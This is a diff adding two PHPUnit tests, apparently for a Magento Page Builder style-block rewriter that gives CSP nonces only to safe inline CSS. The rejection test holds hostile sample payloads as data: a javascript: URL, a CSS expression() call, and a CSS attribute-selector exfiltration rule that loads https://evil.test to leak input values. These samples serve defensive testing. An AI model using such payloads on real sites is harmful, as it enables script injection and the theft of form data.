@@ -221,6 +221,28 @@ class StyleBlockTest extends TestCase
         $this->assertSame($pasted, $this->styleBlock()->rewrite($pasted));
     }
 
+    public function testAcceptsPageBuilderInnerAppearanceAndDirectChildSelectors(): void
+    {
+        $css = '#html-body [data-pb-style="A1B2C3"] [data-element="inner"]{display:flex}'
+            . '#html-body [data-pb-style="A1B2C3"][data-appearance="contained"] > *{max-width:1280px}'
+            . '#html-body [data-pb-style=\'A1B2C3\'] > [data-appearance=\'collage-left\'] > *{margin:0}';
+
+        $rewritten = $this->styleBlock()->rewrite('<style>' . $css . '</style>');
+
+        $this->assertSame('<style nonce="rendered">' . $css . '</style>', $rewritten);
+    }
+
+    public function testRejectsUnsafeDeclarationsAndNonDataAttributeSelectors(): void
+    {
+        $javascriptUrl = '<style>#html-body [data-pb-style="ABC"]{background-image:url(javascript:alert(1))}</style>';
+        $expression = '<style>#html-body [data-pb-style="ABC"]{width:expression(alert(1))}</style>';
+        $exfiltration = '<style>#html-body [data-pb-style="ABC"] input[value^="a"]{background:url(https://evil.test/a)}</style>';
+
+        $this->assertSame($javascriptUrl, $this->styleBlock()->rewrite($javascriptUrl));
+        $this->assertSame($expression, $this->styleBlock()->rewrite($expression));
+        $this->assertSame($exfiltration, $this->styleBlock()->rewrite($exfiltration));
+    }
+
     private function classIn(string $html): string
     {
         return preg_match('/background-image-[0-9a-f]{13,}/', $html, $match) ? $match[0] : '';
